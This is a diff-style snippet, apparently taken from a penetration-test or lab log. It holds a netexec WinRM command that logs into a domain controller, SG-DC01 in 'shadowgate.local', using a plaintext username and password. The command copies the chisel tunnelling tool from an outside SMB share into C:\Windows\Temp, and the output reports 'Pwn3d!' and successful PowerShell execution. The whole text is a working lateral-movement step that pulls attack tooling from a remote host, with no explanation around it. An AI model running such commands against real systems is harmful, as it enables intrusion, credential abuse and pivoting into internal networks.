@@ -1,0 +1,5 @@
+$ nxc winrm 10.0.27.87 -u oscar.m -p 'Shadowgate2!2026' -d shadowgate.local -X 'Copy-Item -Path "\\10.200.150.159\shadow\chisel.exe" -Destination "C:\Windows\Temp\chisel.exe" -Force'
+
+WINRM                    10.0.27.87      5985   SG-DC01          [*] Windows 10 / Server 2019 Build 17763 (name:SG-DC01) (domain:shadowgate.local) 
+WINRM                    10.0.27.87      5985   SG-DC01          [+] shadowgate.local\oscar.m:Shadowgate2!2026 (Pwn3d!)
+WINRM                    10.0.27.87      5985   SG-DC01          [+] Executed command (shell type: powershell)
